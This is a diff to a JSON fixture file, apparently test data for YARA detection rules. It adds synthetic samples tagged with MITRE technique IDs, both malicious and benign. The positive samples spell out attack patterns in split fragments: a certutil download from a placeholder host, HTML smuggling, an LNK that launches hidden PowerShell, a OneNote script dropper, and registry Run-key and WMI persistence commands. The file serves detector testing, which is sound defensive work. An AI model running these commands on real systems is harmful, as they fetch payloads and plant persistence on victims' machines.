@@ -65,6 +65,112 @@
       ]
     },
     {
+      "id": "yara-pos-html-smuggling",
+      "mitre": "T1027.006",
+      "expected": "positive",
+      "source": "synthetic",
+      "expectedRuleIds": ["html_smuggling_pattern"],
+      "payloadParts": [
+        "<html><script>const b = new ",
+        "Blob([atob('QQ==')]); URL.create",
+        "ObjectURL(b);</script></html>"
+      ]
+    },
+    {
+      "id": "yara-pos-lolbin-certutil",
+      "mitre": "T1105",
+      "expected": "positive",
+      "source": "synthetic",
+      "expectedRuleIds": ["windows_lolbins_downloader"],
+      "payloadParts": [
+        "cert",
+        "util.exe -url",
+        "cache -split -f hxxps://cdn.invalid/stage.bin"
+      ]
+    },
+    {
+      "id": "yara-pos-lnk-powershell",
+      "mitre": "T1204.002",
+      "expected": "positive",
+      "source": "synthetic",
+      "expectedRuleIds": ["lnk_shortcut_suspicious_exec"],
+      "payloadHexPrefix": "4C0000000114020000000000C000000000000046",
+      "payloadParts": [
+        "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\",
+        "powershell.exe -NoProfile -WindowStyle Hidden"
+      ]
+    },
+    {
+      "id": "yara-pos-onenote-dropper",
+      "mitre": "T1204.002",
+      "expected": "positive",
+      "source": "synthetic",
+      "expectedRuleIds": ["onenote_embedded_script_dropper"],
+      "payloadHexPrefix": "E4525C7B8CD8A74DAEB15378D02996D3",
+      "payloadParts": [
+        "OneNoteSyntheticSection ",
+        "CreateObject(\"WScript.Shell\") payload.hta"
+      ]
+    },
+    {
+      "id": "yara-pos-registry-run-persist",
+      "mitre": "T1547.001",
+      "expected": "positive",
+      "source": "synthetic",
+      "expectedRuleIds": ["registry_persistence_script"],
+      "payloadParts": [
+        "reg ",
+        "add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run ",
+        "/v Updater /t REG_SZ /d C:\\Users\\Public\\app.exe"
+      ]
+    },
+    {
+      "id": "yara-pos-wmi-subscription",
+      "mitre": "T1546.003",
+      "expected": "positive",
+      "source": "synthetic",
+      "expectedRuleIds": ["wmi_event_subscription_persistence"],
+      "payloadParts": [
+        "Set-WmiInstance -Class __EventFilter ; ",
+        "Set-WmiInstance -Class CommandLineEventConsumer ; ",
+        "Set-WmiInstance -Class __FilterToConsumerBinding"
+      ]
+    },
+    {
+      "id": "yara-neg-lnk-notepad-clean",
+      "expected": "negative",
+      "source": "synthetic",
+      "payloadHexPrefix": "4C0000000114020000000000C000000000000046",
+      "payloadParts": [
+        "C:\\Windows\\System32\\notepad.exe C:\\Users\\user\\Documents\\notas.txt"
+      ]
+    },
+    {
+      "id": "yara-neg-onenote-plain-notes",
+      "expected": "negative",
+      "source": "synthetic",
+      "payloadHexPrefix": "E4525C7B8CD8A74DAEB15378D02996D3",
+      "payloadParts": [
+        "Apuntes de reunion semanal de arquitectura defensiva sin scripts."
+      ]
+    },
+    {
+      "id": "yara-neg-registry-readonly-query",
+      "expected": "negative",
+      "source": "synthetic",
+      "payloadParts": [
+        "Get-ItemProperty -Path 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run'"
+      ]
+    },
+    {
+      "id": "yara-neg-wmi-inventory-query",
+      "expected": "negative",
+      "source": "synthetic",
+      "payloadParts": [
+        "Get-CimInstance -ClassName Win32_OperatingSystem | Select-Object Caption, Version"
+      ]
+    },
+    {
       "id": "yara-neg-ps-admin-clean",
       "expected": "negative",
       "source": "synthetic",
